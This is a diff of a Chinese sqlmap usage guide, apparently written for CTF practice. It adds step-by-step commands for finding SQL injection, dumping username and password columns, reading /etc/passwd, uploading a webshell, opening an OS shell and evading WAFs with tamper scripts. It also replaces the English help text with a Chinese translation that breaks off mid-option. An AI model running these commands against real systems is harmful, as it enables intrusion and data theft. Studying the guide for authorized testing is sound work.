@@ -30,299 +30,270 @@ sqlmap -u "http://target/?id=1" -p id --dbs
 - 测试控制：`--level`、`--risk`、`--technique`、`-p`、`--skip`、`--dbms`、`--tamper`。
 - 枚举导出：`--dbs`、`--tables`、`--columns`、`--dump`、`-D`、`-T`、`-C`。
 完整命令行参数以本节下方“完整参数帮助输出”为准；参数名保留工具原始写法，中文说明用于快速判断比赛场景。GUI 工具如果没有命令行帮助，会在这里标注入口和使用方式。
+### 一、环境准备与基础认知
 
+SQLMap 支持 Python 2.7 与 3.x，Kali Linux 已预装。其他系统可通过 Git 克隆仓库运行。[](https://cloud.baidu.com/article/3584559#1)[](https://github.com/sqlmapproject/sqlmap/blob/0e3c13741aecc42dce4536d8a11d832c074d0fb5/README.md)
+
+**核心原则**：在自动化或脚本调用中，务必加入 `--batch` 参数，让工具遇到交互提示时自动选择默认选项，避免流程卡死。[](https://github.com/zyrexnn/cybermes/blob/657b5b27947cc614cc4b2f3752efa86f58317099/knowledge/strix-skills/tooling/sqlmap.md)[](https://github.com/samugit83/redamon/blob/046921e65f7168bbc15946a257df4d14663e9b56/agentic/skills/tooling/sqlmap.md#1)
+
+基础语法结构如下：
+
+```bash
+sqlmap -u "<目标URL>" [选项]
+```
+
+---
+
+### 二、目标指定：从 URL 到原始请求
+
+SQLMap 支持多种方式定位注入点，选择取决于你手头的信息。
+
+**1. 直接指定 URL（GET 请求）**  
+最基础的用法，适用于参数在 URL 中的场景：
+```bash
+sqlmap -u "http://target.com/page.php?id=1" --batch
+```
+
+若 URL 中有多个参数，可用 `-p` 精确指定要测试的参数，避免无效探测：[](https://github.com/zyrexnn/cybermes/blob/657b5b27947cc614cc4b2f3752efa86f58317099/knowledge/strix-skills/tooling/sqlmap.md)
+
+```bash
+sqlmap -u "http://target.com/page.php?id=1&cat=2" -p id --batch
+```
+
+**2. POST 请求数据**  
+使用 `--data` 传入 POST 体：
+
+```bash
+sqlmap -u "http://target.com/login.php" --data="user=admin&pass=test" -p pass --batch
+```
+
+**3. 从文件加载原始请求（推荐）**  
+当请求包含复杂头部、Cookie 或 CSRF Token 时，最可靠的方式是在 Burp Suite 中抓包，保存为文本文件（如 `request.txt`），然后用 `-r` 加载：
+
+```bash
+sqlmap -r request.txt -p id --batch
+```
+
+这种方式能完整保留认证上下文，避免手动拼接遗漏。[](https://www.kali.org/tools/sqlmap/)[](https://cloud.tencent.com.cn/developer/article/2598893?policyId=1003#1)
+
+**4. 自动解析表单**  
+若不确定参数，可让 SQLMap 自动爬取页面表单：
+
+```bash
+sqlmap -u "http://target.com/login.php" --forms --batch
+```
+
+---
+
+### 三、检测调优：控制强度与风险
+
+默认配置较为保守。根据目标响应和防护情况，可调整以下参数。
+
+|参数|作用|建议|
+|---|---|---|
+|`--level`|测试深度（1-5，默认1）|从 1 或 2 起步。若未发现注入点，再逐步提升至 3-5，会增加测试的参数位置和 Payload 数量[](https://github.com/zyrexnn/cybermes/blob/657b5b27947cc614cc4b2f3752efa86f58317099/knowledge/strix-skills/tooling/sqlmap.md)[](https://github.com/samugit83/redamon/blob/046921e65f7168bbc15946a257df4d14663e9b56/agentic/skills/tooling/sqlmap.md#1)|
+|`--risk`|风险等级（1-3，默认1）|**保持为 1**，除非明确需要测试基于 `UPDATE` 等可能修改数据的 Payload。风险 3 可能对目标数据造成破坏[](https://www.kali.org/tools/sqlmap/)[](https://github.com/samugit83/redamon/blob/046921e65f7168bbc15946a257df4d14663e9b56/agentic/skills/tooling/sqlmap.md#1)|
+|`--technique`|指定注入技术|字母含义：`B` 布尔盲注、`E` 报错、`U` 联合查询、`S` 堆叠、`T` 时间盲注、`Q` 内联。例如仅测时间盲注：`--technique=T`[](https://github.com/samugit83/redamon/blob/046921e65f7168bbc15946a257df4d14663e9b56/agentic/skills/tooling/sqlmap.md#1)[](https://hacktricks.wiki/en/pentesting-web/sql-injection/sqlmap.html)|
+|`--dbms`|强制指定数据库类型|已知后端为 MySQL 时加 `--dbms=mysql`，可跳过指纹识别，提速并减少噪音[](https://www.kali.org/tools/sqlmap/)[](https://github.com/samugit83/redamon/blob/046921e65f7168bbc15946a257df4d14663e9b56/agentic/skills/tooling/sqlmap.md#1)|
+|`--flush-session`|清除会话缓存|修改了请求文件或参数后重测，或结果与手工验证不符时使用，强制重新开始[](https://www.kali.org/tools/sqlmap/)[](https://github.com/zyrexnn/cybermes/blob/657b5b27947cc614cc4b2f3752efa86f58317099/knowledge/strix-skills/tooling/sqlmap.md)|
+
+---
+
+### 四、数据枚举：从库名到数据行
+
+确认注入点后，按层级逐步提取数据。**建议从窄范围开始，避免直接 `--dump-all`**。
+
+**第一步：获取基本信息**
+
+```bash
+sqlmap -r request.txt --batch --current-db --current-user --is-dba
+```
+
+这会告诉你当前数据库名、连接用户以及是否具备 DBA 权限，帮助判断后续可利用的深度。[](https://www.kali.org/tools/sqlmap/)[](https://pentesterlab.com/glossary/sqlmap#1)
+
+**第二步：列出数据库**
+
+```bash
+sqlmap -r request.txt --batch --dbs
+```
+
+**第三步：列出指定库的表**
+
+```bash
+sqlmap -r request.txt --batch -D <库名> --tables
+```
+
+**第四步：列出指定表的列**
+
+```bash
+sqlmap -r request.txt --batch -D <库名> -T <表名> --columns
+```
+
+**第五步：导出指定列的数据**
+
+```bash
+sqlmap -r request.txt --batch -D <库名> -T <表名> -C "username,password" --dump
+```
+
+使用 `-C` 精确指定列，比导出整表更高效且对目标影响更小。[](https://github.com/zyrexnn/cybermes/blob/657b5b27947cc614cc4b2f3752efa86f58317099/knowledge/strix-skills/tooling/sqlmap.md)[](https://github.com/zyrexnn/cybermes/blob/657b5b27947cc614cc4b2f3752efa86f58317099/knowledge/strix-skills/tooling/sqlmap.md#1)
+
+---
+
+### 五、进阶利用：文件与系统权限
+
+仅在确认具备相应权限（如 DBA、`FILE` 权限）且授权范围允许时使用。
+
+**读取服务器文件**：
+
+```bash
+sqlmap -r request.txt --batch --file-read="/etc/passwd"
+```
+
+**写入文件（如 WebShell）**：
+
+```bash
+sqlmap -r request.txt --batch --file-write="local_shell.php" --file-dest="/var/www/html/shell.php"
+```
+
+**获取操作系统 Shell**：
+
+```bash
+sqlmap -r request.txt --batch --os-shell
+```
+
+注意：`--os-shell` 会在目标上创建后门文件，属于高侵入性操作，仅在明确许可的渗透测试中使用。[](https://github.com/samugit83/redamon/blob/046921e65f7168bbc15946a257df4d14663e9b56/agentic/skills/tooling/sqlmap.md#1)[](https://pentesterlab.com/glossary/sqlmap#1)
+
+---
+
+### 六、规避 WAF 与过滤
+
+当目标存在 Web 应用防火墙或输入过滤时，默认 Payload 可能被拦截。`--tamper` 脚本会对 Payload 进行变形。
+
+**常用组合**（按逗号分隔）：
+
+```bash
+sqlmap -r request.txt --batch --tamper="space2comment,randomcase,between"
+```
+
+- `space2comment`：将空格替换为 `/**/`，绕过空格过滤。[](https://cloud.tencent.com.cn/developer/article/2598893?policyId=1003#1)
+    
+- `randomcase`：随机大小写关键字（如 `SeLeCt`），绕过简单关键字匹配。[](https://cloud.tencent.com.cn/developer/article/2598893?policyId=1003#1)
+    
+- `between`：用 `BETWEEN` 替代大于/小于符号。[](https://pentesterlab.com/glossary/sqlmap#1)
+    
+
+若不确定 WAF 类型，可先尝试 `--random-agent` 配合基础 tamper 链，观察是否仍被拦截，再逐步调整。
+
+---
+
+### 七、常见问题排查
+
+|现象|可能原因与处理|
+|---|---|
+|扫描卡在时间盲注检测|网络延迟导致误判。增加 `--time-sec=8` 并降低 `--threads`（如 3）[](https://github.com/samugit83/redamon/blob/046921e65f7168bbc15946a257df4d14663e9b56/agentic/skills/tooling/sqlmap.md#1)|
+|明明存在注入却检测不到|尝试提升 `--level`，或用 `--flush-session` 清除旧缓存后重试[](https://github.com/zyrexnn/cybermes/blob/657b5b27947cc614cc4b2f3752efa86f58317099/knowledge/strix-skills/tooling/sqlmap.md)|
+|POST 请求全部返回登录页/拒绝|检查 `--cookie` 或 `-r` 文件中的 Session/Token 是否已过期，更新后重试|
+|枚举数据时权限不足|当前数据库用户可能无权读取系统表或目标表，尝试 `--current-user` 和 `--privileges` 确认权限范围[](https://github.com/sqlmapproject/sqlmap/wiki/FAQ#1)|
+
+---
+
+**最后提醒**：`--risk=3` 和 `--dump-all` 应视为“核选项”，仅在授权明确、且你完全清楚潜在影响时使用。日常检测中，保持 `--level=2 --risk=1` 并配合精确的 `-p` 与 `-C` 参数，是效率与安全之间较好的平衡。
 ## 完整参数帮助输出
 
 ### sqlmap -hh --disable-coloring
 
 ```text
-        ___
-       __H__
- ___ ___[(]_____ ___ ___  {1.10.3#stable}
+___
+__H__
+___ ___[(]_____ ___ ___  {1.10.3#stable}
 |_ -| . ["]     | .'| . |
 |___|_  [(]_|_|_|__,|  _|
-      |_|V...       |_|   https://sqlmap.org
+|_|V...       |_|   https://sqlmap.org
 
-Usage: python3 sqlmap [options]
+用法：python3 sqlmap [选项]
 
-Options:
-  -h, --help            Show basic help message and exit
-  -hh                   Show advanced help message and exit
-  --version             Show program's version number and exit
-  -v VERBOSE            Verbosity level: 0-6 (default 1)
+选项：
+-h, --help            显示基本帮助信息并退出  
+-hh                   显示高级帮助信息并退出  
+--version             显示程序版本号并退出  
+-v VERBOSE            详细程度：0-6（默认为1）
 
-  Target:
-    At least one of these options has to be provided to define the target(s)
+目标：
+必须至少提供以下选项之一以定义目标：
 
-    -u URL, --url=URL   Target URL (e.g. "http://www.site.com/vuln.php?id=1")
-    -d DIRECT           Connection string for direct database connection
-    -l LOGFILE          Parse target(s) from Burp or WebScarab proxy log file
-    -m BULKFILE         Scan multiple targets given in a textual file
-    -r REQUESTFILE      Load HTTP request from a file
-    -g GOOGLEDORK       Process Google dork results as target URLs
-    -c CONFIGFILE       Load options from a configuration INI file
+-u URL, --url=URL    目标URL（例如："http://www.site.com/vuln.php?id=1"）  
+-d DIRECT         直接数据库连接的连接字符串  
+-l LOGFILE        从Burp或WebScarab代理日志文件中解析目标  
+-m BULKFILE       从文本文件中扫描多个目标  
+-r REQUESTFILE     从文件加载HTTP请求  
+-g GOOGLEDORK      将Google dork结果处理为目标URL  
+-c CONFIGFILE      从配置INI文件加载选项
 
-  Request:
-    These options can be used to specify how to connect to the target URL
+请求：
+这些选项可用于指定连接目标URL的方式：
 
-    -A AGENT, --user..  HTTP User-Agent header value
-    -H HEADER, --hea..  Extra header (e.g. "X-Forwarded-For: 127.0.0.1")
-    --method=METHOD     Force usage of given HTTP method (e.g. PUT)
-    --data=DATA         Data string to be sent through POST (e.g. "id=1")
-    --param-del=PARA..  Character used for splitting parameter values (e.g. &)
-    --cookie=COOKIE     HTTP Cookie header value (e.g. "PHPSESSID=a8d127e..")
-    --cookie-del=COO..  Character used for splitting cookie values (e.g. ;)
-    --live-cookies=L..  Live cookies file used for loading up-to-date values
-    --load-cookies=L..  File containing cookies in Netscape/wget format
-    --drop-set-cookie   Ignore Set-Cookie header from response
-    --http1.0           Use HTTP version 1.0 (old)
-    --http2             Use HTTP version 2 (experimental)
-    --mobile            Imitate smartphone through HTTP User-Agent header
-    --random-agent      Use randomly selected HTTP User-Agent header value
-    --host=HOST         HTTP Host header value
-    --referer=REFERER   HTTP Referer header value
-    --headers=HEADERS   Extra headers (e.g. "Accept-Language: fr\nETag: 123")
-    --auth-type=AUTH..  HTTP authentication type (Basic, Digest, Bearer, ...)
-    --auth-cred=AUTH..  HTTP authentication credentials (name:password)
-    --auth-file=AUTH..  HTTP authentication PEM cert/private key file
-    --abort-code=ABO..  Abort on (problematic) HTTP error code(s) (e.g. 401)
-    --ignore-code=IG..  Ignore (problematic) HTTP error code(s) (e.g. 401)
-    --ignore-proxy      Ignore system default proxy settings
-    --ignore-redirects  Ignore redirection attempts
-    --ignore-timeouts   Ignore connection timeouts
-    --proxy=PROXY       Use a proxy to connect to the target URL
-    --proxy-cred=PRO..  Proxy authentication credentials (name:password)
-    --proxy-file=PRO..  Load proxy list from a file
-    --proxy-freq=PRO..  Requests between change of proxy from a given list
-    --tor               Use Tor anonymity network
-    --tor-port=TORPORT  Set Tor proxy port other than default
-    --tor-type=TORTYPE  Set Tor proxy type (HTTP, SOCKS4 or SOCKS5 (default))
-    --check-tor         Check to see if Tor is used properly
-    --delay=DELAY       Delay in seconds between each HTTP request
-    --timeout=TIMEOUT   Seconds to wait before timeout connection (default 30)
-    --retries=RETRIES   Retries when the connection timeouts (default 3)
-    --retry-on=RETRYON  Retry request on regexp matching content (e.g. "drop")
-    --randomize=RPARAM  Randomly change value for given parameter(s)
-    --safe-url=SAFEURL  URL address to visit frequently during testing
-    --safe-post=SAFE..  POST data to send to a safe URL
-    --safe-req=SAFER..  Load safe HTTP request from a file
-    --safe-freq=SAFE..  Regular requests between visits to a safe URL
-    --skip-urlencode    Skip URL encoding of payload data
-    --skip-xmlencode    Skip safe encoding of payload data for SOAP/XML
-    --csrf-token=CSR..  Parameter used to hold anti-CSRF token
-    --csrf-url=CSRFURL  URL address to visit for extraction of anti-CSRF token
-    --csrf-method=CS..  HTTP method to use during anti-CSRF token page visit
-    --csrf-data=CSRF..  POST data to send during anti-CSRF token page visit
-    --csrf-retries=C..  Retries for anti-CSRF token retrieval (default 0)
-    --force-ssl         Force usage of SSL/HTTPS
-    --chunked           Use HTTP chunked transfer encoded (POST) requests
-    --hpp               Use HTTP parameter pollution method
-    --eval=EVALCODE     Evaluate provided Python code before the request (e.g. "import hashlib;id2=hashlib.md5(id).hexdigest()")
+-A AGENT, --user..  HTTP User-Agent 头部值  
+-H HEADER, --hea..  额外的头部信息（例如 "X-Forwarded-For: 127.0.0.1"）  
+--method=METHOD     强制使用指定的HTTP方法（例如 PUT）  
+--data=DATA         通过POST发送的数据字符串（例如 "id=1"）  
+--param-del=PARA..  用于分割参数值的字符（例如 &）  
+--cookie=COOKIE     HTTP Cookie头部值（例如 "PHPSESSID=a8d127e.."）  
+--cookie-del=COO..  用于分割Cookie值的字符（例如 ;）  
+--live-cookies=L..  用于加载最新值的Live Cookies文件  
+--load-cookies=L..  包含Netscape/wget格式Cookie的文件  
+--drop-set-cookie   忽略响应中的Set-Cookie头部  
+--http1.0           使用HTTP 1.0版本（旧版）  
+--http2             使用HTTP 2版本（实验性）  
+--mobile            通过HTTP User-Agent头部模拟智能手机  
+--random-agent      随机选择HTTP User-Agent头部值  
+--host=HOST         HTTP Host头部值  
+--referer=REFERER   HTTP Referer头部值  
+--headers=HEADERS   额外的头部信息（例如 "Accept-Language: fr\nETag: 123"）  
+--auth-type=AUTH..  HTTP 认证类型（Basic、Digest、Bearer 等）  
+--auth-cred=AUTH..  HTTP 认证凭据（用户名:密码）  
+--auth-file=AUTH..  HTTP 认证 PEM 证书/私钥文件  
+--abort-code=ABO..  当出现（问题）HTTP 错误代码时终止连接（例如 401）  
+--ignore-code=IG..  忽略（问题）HTTP 错误代码（例如 401）  
+--ignore-proxy      忽略系统默认的代理设置  
+--ignore-redirects  忽略重定向尝试  
+--ignore-timeouts   忽略连接超时  
+--proxy=PROXY       使用代理连接目标 URL  
+--proxy-cred=PRO..  代理认证凭据（用户名:密码）  
+--proxy-file=PRO..  从文件加载代理列表  
+--proxy-freq=PRO..  在切换代理列表之间请求的间隔次数  
+--tor               使用 Tor 匿名网络  
+--tor-port=TORPORT  设置非默认的 Tor 代理端口  
+--tor-type=TORTYPE  设置 Tor 代理类型（HTTP、SOCKS4 或 SOCKS5，默认）  
+--check-tor         检查是否正确使用了 Tor  
+--delay=DELAY       每次 HTTP 请求之间的延迟（秒）  
+--timeout=TIMEOUT   连接超时前等待的时间（默认 30 秒）  
+--retries=RETRIES   连接超时时重试次数（默认 3）
+--retry-on=RETRYON  当请求内容匹配正则表达式时重试（例如：“drop”）
+--randomize=RPARAM  随机更改指定参数的值
+--safe-url=SAFEURL  测试期间频繁访问的URL地址
+--safe-post=SAFE..  向安全URL发送的POST数据
+--safe-req=SAFER..  从文件加载安全HTTP请求
+--safe-freq=SAFE..  访问安全URL之间的常规请求
+--skip-urlencode    跳过有效负载数据的URL编码
+--skip-xmlencode    跳过SOAP/XML格式下有效负载数据的安全编码
+--csrf-token=CSR..  用于存储反CSRF令牌的参数
+--csrf-url=CSRFURL  提取反CSRF令牌时访问的URL地址
+--csrf-method=CS..  在访问反CSRF令牌页面时使用的HTTP方法
+--csrf-data=CSRF..  在访问反CSRF令牌页面时发送的POST数据
+--csrf-retries=C..  反CSRF令牌获取的重试次数（默认0）
+--force-ssl         强制使用SSL/HTTPS
+--chunked           使用HTTP分块传输编码（POST）请求
+--hpp               使用HTTP参数污染方法
+--eval=EVALCODE     在请求前执行提供的Python代码（例如：“import hashlib;id2=hashlib.md5(id).hexdigest()”）
 
-  Optimization:
-    These options can be used to optimize the performance of sqlmap
+优化：
+这些选项可用于优化 sqlmap 的性能：
 
-    -o                  Turn on all optimization switches
-    --predict-output    Predict common queries output
-    --keep-alive        Use persistent HTTP(s) connections
-    --null-connection   Retrieve page length without actual HTTP response body
-    --threads=THREADS   Max number of concurrent HTTP(s) requests (default 1)
+-o                  启用所有优化开关  
+--predict-output    预测常见查询的输出  
+--keep-alive        使用持久化的 HTTP 连接  
+--null-c
 
-  Injection:
-    These options can be used to specify which parameters to test for, provide custom injection payloads and optional tampering scripts
 
-    -p TESTPARAMETER    Testable parameter(s)
-    --skip=SKIP         Skip testing for given parameter(s)
-    --skip-static       Skip testing parameters that not appear to be dynamic
-    --param-exclude=..  Regexp to exclude parameters from testing (e.g. "ses")
-    --param-filter=P..  Select testable parameter(s) by place (e.g. "POST")
-    --dbms=DBMS         Force back-end DBMS to provided value
-    --dbms-cred=DBMS..  DBMS authentication credentials (user:password)
-    --os=OS             Force back-end DBMS operating system to provided value
-    --invalid-bignum    Use big numbers for invalidating values
-    --invalid-logical   Use logical operations for invalidating values
-    --invalid-string    Use random strings for invalidating values
-    --no-cast           Turn off payload casting mechanism
-    --no-escape         Turn off string escaping mechanism
-    --prefix=PREFIX     Injection payload prefix string
-    --suffix=SUFFIX     Injection payload suffix string
-    --tamper=TAMPER     Use given script(s) for tampering injection data
 
-  Detection:
-    These options can be used to customize the detection phase
-
-    --level=LEVEL       Level of tests to perform (1-5, default 1)
-    --risk=RISK         Risk of tests to perform (1-3, default 1)
-    --string=STRING     String to match when query is evaluated to True
-    --not-string=NOT..  String to match when query is evaluated to False
-    --regexp=REGEXP     Regexp to match when query is evaluated to True
-    --code=CODE         HTTP code to match when query is evaluated to True
-    --smart             Perform thorough tests only if positive heuristic(s)
-    --text-only         Compare pages based only on the textual content
-    --titles            Compare pages based only on their titles
-
-  Techniques:
-    These options can be used to tweak testing of specific SQL injection techniques
-
-    --technique=TECH..  SQL injection techniques to use (default "BEUSTQ")
-    --time-sec=TIMESEC  Seconds to delay the DBMS response (default 5)
-    --disable-stats     Disable the statistical model for detecting the delay
-    --union-cols=UCOLS  Range of columns to test for UNION query SQL injection
-    --union-char=UCHAR  Character to use for bruteforcing number of columns
-    --union-from=UFROM  Table to use in FROM part of UNION query SQL injection
-    --union-values=U..  Column values to use for UNION query SQL injection
-    --dns-domain=DNS..  Domain name used for DNS exfiltration attack
-    --second-url=SEC..  Resulting page URL searched for second-order response
-    --second-req=SEC..  Load second-order HTTP request from file
-
-  Fingerprint:
-    -f, --fingerprint   Perform an extensive DBMS version fingerprint
-
-  Enumeration:
-    These options can be used to enumerate the back-end database management system information, structure and data contained in the tables
-
-    -a, --all           Retrieve everything
-    -b, --banner        Retrieve DBMS banner
-    --current-user      Retrieve DBMS current user
-    --current-db        Retrieve DBMS current database
-    --hostname          Retrieve DBMS server hostname
-    --is-dba            Detect if the DBMS current user is DBA
-    --users             Enumerate DBMS users
-    --passwords         Enumerate DBMS users password hashes
-    --privileges        Enumerate DBMS users privileges
-    --roles             Enumerate DBMS users roles
-    --dbs               Enumerate DBMS databases
-    --tables            Enumerate DBMS database tables
-    --columns           Enumerate DBMS database table columns
-    --schema            Enumerate DBMS schema
-    --count             Retrieve number of entries for table(s)
-    --dump              Dump DBMS database table entries
-    --dump-all          Dump all DBMS databases tables entries
-    --search            Search column(s), table(s) and/or database name(s)
-    --comments          Check for DBMS comments during enumeration
-    --statements        Retrieve SQL statements being run on DBMS
-    -D DB               DBMS database to enumerate
-    -T TBL              DBMS database table(s) to enumerate
-    -C COL              DBMS database table column(s) to enumerate
-    -X EXCLUDE          DBMS database identifier(s) to not enumerate
-    -U USER             DBMS user to enumerate
-    --exclude-sysdbs    Exclude DBMS system databases when enumerating tables
-    --pivot-column=P..  Pivot column name
-    --where=DUMPWHERE   Use WHERE condition while table dumping
-    --start=LIMITSTART  First dump table entry to retrieve
-    --stop=LIMITSTOP    Last dump table entry to retrieve
-    --first=FIRSTCHAR   First query output word character to retrieve
-    --last=LASTCHAR     Last query output word character to retrieve
-    --sql-query=SQLQ..  SQL statement to be executed
-    --sql-shell         Prompt for an interactive SQL shell
-    --sql-file=SQLFILE  Execute SQL statements from given file(s)
-
-  Brute force:
-    These options can be used to run brute force checks
-
-    --common-tables     Check existence of common tables
-    --common-columns    Check existence of common columns
-    --common-files      Check existence of common files
-
-  User-defined function injection:
-    These options can be used to create custom user-defined functions
-
-    --udf-inject        Inject custom user-defined functions
-    --shared-lib=SHLIB  Local path of the shared library
-
-  File system access:
-    These options can be used to access the back-end database management system underlying file system
-
-    --file-read=FILE..  Read a file from the back-end DBMS file system
-    --file-write=FIL..  Write a local file on the back-end DBMS file system
-    --file-dest=FILE..  Back-end DBMS absolute filepath to write to
-
-  Operating system access:
-    These options can be used to access the back-end database management system underlying operating system
-
-    --os-cmd=OSCMD      Execute an operating system command
-    --os-shell          Prompt for an interactive operating system shell
-    --os-pwn            Prompt for an OOB shell, Meterpreter or VNC
-    --os-smbrelay       One click prompt for an OOB shell, Meterpreter or VNC
-    --os-bof            Stored procedure buffer overflow exploitation
-    --priv-esc          Database process user privilege escalation
-    --msf-path=MSFPATH  Local path where Metasploit Framework is installed
-    --tmp-path=TMPPATH  Remote absolute path of temporary files directory
-
-  Windows registry access:
-    These options can be used to access the back-end database management system Windows registry
-
-    --reg-read          Read a Windows registry key value
-    --reg-add           Write a Windows registry key value data
-    --reg-del           Delete a Windows registry key value
-    --reg-key=REGKEY    Windows registry key
-    --reg-value=REGVAL  Windows registry key value
-    --reg-data=REGDATA  Windows registry key value data
-    --reg-type=REGTYPE  Windows registry key value type
-
-  General:
-    These options can be used to set some general working parameters
-
-    -s SESSIONFILE      Load session from a stored (.sqlite) file
-    -t TRAFFICFILE      Log all HTTP traffic into a textual file
-    --abort-on-empty    Abort data retrieval on empty results
-    --answers=ANSWERS   Set predefined answers (e.g. "quit=N,follow=N")
-    --base64=BASE64P..  Parameter(s) containing Base64 encoded data
-    --base64-safe       Use URL and filename safe Base64 alphabet (RFC 4648)
-    --batch             Never ask for user input, use the default behavior
-    --binary-fields=..  Result fields having binary values (e.g. "digest")
-    --check-internet    Check Internet connection before assessing the target
-    --cleanup           Clean up the DBMS from sqlmap specific UDF and tables
-    --crawl=CRAWLDEPTH  Crawl the website starting from the target URL
-    --crawl-exclude=..  Regexp to exclude pages from crawling (e.g. "logout")
-    --csv-del=CSVDEL    Delimiting character used in CSV output (default ",")
-    --charset=CHARSET   Blind SQL injection charset (e.g. "0123456789abcdef")
-    --dump-file=DUMP..  Store dumped data to a custom file
-    --dump-format=DU..  Format of dumped data (CSV (default), HTML or SQLITE)
-    --encoding=ENCOD..  Character encoding used for data retrieval (e.g. GBK)
-    --eta               Display for each output the estimated time of arrival
-    --flush-session     Flush session files for current target
-    --forms             Parse and test forms on target URL
-    --fresh-queries     Ignore query results stored in session file
-    --gpage=GOOGLEPAGE  Use Google dork results from specified page number
-    --har=HARFILE       Log all HTTP traffic into a HAR file
-    --hex               Use hex conversion during data retrieval
-    --output-dir=OUT..  Custom output directory path
-    --parse-errors      Parse and display DBMS error messages from responses
-    --preprocess=PRE..  Use given script(s) for preprocessing (request)
-    --postprocess=PO..  Use given script(s) for postprocessing (response)
-    --repair            Redump entries having unknown character marker (?)
-    --save=SAVECONFIG   Save options to a configuration INI file
-    --scope=SCOPE       Regexp for filtering targets
-    --skip-heuristics   Skip heuristic detection of vulnerabilities
-    --skip-waf          Skip heuristic detection of WAF/IPS protection
-    --table-prefix=T..  Prefix used for temporary tables (default: "sqlmap")
-    --test-filter=TE..  Select tests by payloads and/or titles (e.g. ROW)
-    --test-skip=TEST..  Skip tests by payloads and/or titles (e.g. BENCHMARK)
-    --time-limit=TIM..  Run with a time limit in seconds (e.g. 3600)
-    --unsafe-naming     Disable escaping of DBMS identifiers (e.g. "user")
-    --web-root=WEBROOT  Web server document root directory (e.g. "/var/www")
-
-  Miscellaneous:
-    These options do not fit into any other category
-
-    -z MNEMONICS        Use short mnemonics (e.g. "flu,bat,ban,tec=EU")
-    --alert=ALERT       Run host OS command(s) when SQL injection is found
-    --beep              Beep on question and/or when vulnerability is found
-    --dependencies      Check for missing (optional) sqlmap dependencies
-    --disable-coloring  Disable console output coloring
-    --disable-hashing   Disable hash analysis on table dumps
-    --gui               Experimental Tkinter GUI
-    --list-tampers      Display list of available tamper scripts
-    --no-logging        Disable logging to a file
-    --no-truncate       Disable console output truncation (e.g. long entr...)
-    --offline           Work in offline mode (only use session data)
-    --purge             Safely remove all content from sqlmap data directory
-    --results-file=R..  Location of CSV results file in multiple targets mode
-    --shell             Prompt for an interactive sqlmap shell
-    --tmp-dir=TMPDIR    Local directory for storing temporary files
-    --tui               Experimental ncurses TUI
-    --unstable          Adjust options for unstable connections
-    --update            Update sqlmap
-    --wizard            Simple wizard interface for beginner users
 ```
